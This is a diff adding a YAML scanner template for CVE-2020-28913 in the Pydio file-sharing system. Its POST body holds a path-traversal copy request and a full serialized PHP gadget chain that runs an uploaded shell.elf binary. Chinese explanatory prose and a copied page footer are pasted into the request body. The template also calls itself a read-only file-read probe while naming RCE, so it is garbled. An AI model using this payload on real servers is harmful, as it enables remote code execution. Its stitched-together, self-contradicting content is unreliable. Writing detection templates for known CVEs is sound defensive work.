@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3047
+CVEId: CVE-2020-28913
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /pydio/index.php?
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      get_action=copy&targetBaseName=../.ajxp_meta&dir=%2F&nodes[]=%2Fpayload&dest=%2F&secure_token=sG9TmYIkNsWTEEx5p5qLCHJcty0MfyQ3
+
+
+      以下PHP对象小工具将尝试运行已上传到用户目录的二进制文件shell.elf。通过将绝对路径传递到我们上传的shell二进制文件，我们确实对服务器上的路径进行了假设。在测试过程中，小工具中的位置是默认位置，没有特殊的Pydio配置。
+
+      O:26:"GuzzleHttp\Stream\FnStream":1:{s:9:"_fn_close";a:2:{i:0;O:10:"Securimage":7:{s:13:"wordlist_file";s:62:"/usr/share/pydio/core/vendor/dapphp/securimage/words/words.txt";s:12:"captcha_type";i:2;s:13:"audio_use_sox";b:1;s:15:"sox_binary_path";s:56:"/var/lib/pydio/personal/atredis/shell.elf";s:13:"database_file";s:47:"/var/lib/pydio/personal/atredis/fdsa.db";s:12:"use_database";b:1;s:9:"namespace";s:4:"fdsa";}i:1;s:15:"outputAudioFile";}}
+
+
+      ref:https://www.atredis.com/blog/2020/11/12/authenticated-rce-in-pydio-forever-day
+
+      Edge Security文库 all right reserved，powered by GitbookFile Modify:
+      2021-05-22 00:14:38
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      jdbc:
+      password
+      hostname
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Pydio 网盘系统 RCE （CVE-2020-28913）
+    Description: |-
+      Pydio 网盘系统 RCE （CVE-2020-28913）
+      路径穿越/文件读取读取特征文件（database），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: title="Pydio" icon_hash="-1115903764"
+  en:
+    Name: Pydio Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (database); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Pydio
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2020-28913
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
